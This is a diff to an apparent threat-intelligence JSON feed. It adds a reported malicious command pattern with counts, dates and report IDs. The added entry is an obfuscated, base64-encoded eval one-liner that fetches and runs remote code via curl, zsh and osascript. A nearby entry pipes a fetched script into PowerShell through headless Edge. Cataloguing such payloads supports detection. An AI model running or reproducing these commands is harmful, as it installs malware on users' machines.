@@ -1057,6 +1057,19 @@
     ]
   },
   {
+    "Pattern": "_fa36=bf48d5;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8xYWY1MGJmOTIxYmNiN2I2YzNjOGZhZDE0NzVmZjZlMjQxNWMyZmY4NzdmOWVkZWVkMDM2MjY5ZDk1MjZiYjZhJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-10T10:46:31.850000+00:00",
+    "LastSeen": "2026-12-10T10:46:31.850000+00:00",
+    "ReportIds": [
+      "cmxhfmesw01ap0omlv49v3cdr"
+    ],
+    "PayloadExamples": [
+      "_fa36=bf48d5;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8xYWY1MGJmOTIxYmNiN2I2YzNjOGZhZDE0NzVmZjZlMjQxNWMyZmY4NzdmOWVkZWVkMDM2MjY5ZDk1MjZiYjZhJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
+    ]
+  },
+  {
     "Pattern": "cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m <URL>>w5g&f^indstr /c:\"$mtbimcdt=1\" w5g>zqx.ps1&type zqx.ps1|power^shell -",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
